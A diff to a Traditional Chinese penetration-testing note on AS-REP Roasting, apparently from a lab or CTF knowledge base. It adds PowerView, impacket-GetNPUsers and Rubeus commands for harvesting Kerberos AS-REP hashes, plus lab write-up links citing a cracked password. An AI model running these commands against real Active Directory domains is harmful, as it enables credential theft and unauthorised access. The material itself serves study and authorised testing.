@@ -15,7 +15,14 @@ AS-REP Roasting 是一種針對 Active Directory 域內**未啟用「需要 Kerb
 
 ## 🛠️ 常見利用與繞過技巧
 
-### 1. 獲取域帳戶雜湊值 (GetNPUsers)
+### 1. 檢測未啟用預先驗證帳戶
+在發起請求前，可透過 PowerView 列舉標記為 `DONT_REQ_PREAUTH` 的帳戶：
+```powershell
+# PowerView 查詢未啟用 Kerberos Pre-Authentication 的帳戶
+Get-DomainUser -PreauthNotRequired
+```
+
+### 2. 獲取域帳戶雜湊值 (GetNPUsers)
 使用 Impacket 工具套件中的 `GetNPUsers.py`，向域控（KDC）請求並下載未啟用預先驗證帳戶的 AS-REP Hash：
 ```bash
 # 以已知的域帳密列舉並請求 Hash (會自動輸出至指定檔案)
@@ -23,13 +30,23 @@ impacket-GetNPUsers -dc-ip <DC_IP> -request -outputfile <output_filename.asrepro
 
 # 若已知使用者名稱且無憑證，可直接嘗試
 impacket-GetNPUsers -dc-ip <DC_IP> -request sub.poseidon.yzx/chen
+
+# 針對已知使用者名單暴力列舉請求
+impacket-GetNPUsers -dc-ip <DC_IP> -usersfile users.txt -format hashcat -outputfile hashes.asreproast <DOMAIN>/
 ```
 
-### 2. 離線 Hash 破解
+### 3. Windows 本地工具利用 (Rubeus)
+在已獲得 Windows 網域主機 Shell 時，可直接使用 Rubeus 於本地請求 Hash：
+```powershell
+.\Rubeus.exe asreproast /format:hashcat /outfile:hashes.asreproast
+```
+
+### 4. 離線 Hash 破解
 詳細的離線 Hash 破解指令可參考 [[hash-cracking#2. Kerberos AS-REP 破解 (Mode 18200)|密碼與雜湊值破解 - Kerberos AS-REP 破解]]，使用 `hashcat` 模式 `18200`（Kerberos 5 AS-REP etype 23）或 `john` 進行字典爆破。
 
 ---
 
 # 實戰關聯
 *   **靶機應用實例**：
+    *   [[Windows Active Directory 驗證]]（使用已知使用者名稱列表配合 `impacket-GetNPUsers` 檢索未啟用 Kerberos 預先驗證的帳戶，成功提取 `pete` 的 AS-REP Hash 並以 `hashcat` 離線破解出明文密碼）。
     *   [[Poseidon]]（使用域帳戶 `Eric.Wallows` 的憑證，使用 `impacket-GetNPUsers` 對網域進行 AS-REP Roasting。成功請求到帳戶 `chen` 的 AS-REP Hash，並使用 `hashcat` 模式 18200 破解出密碼 `freedom`，成功擴展內網存取權限）。
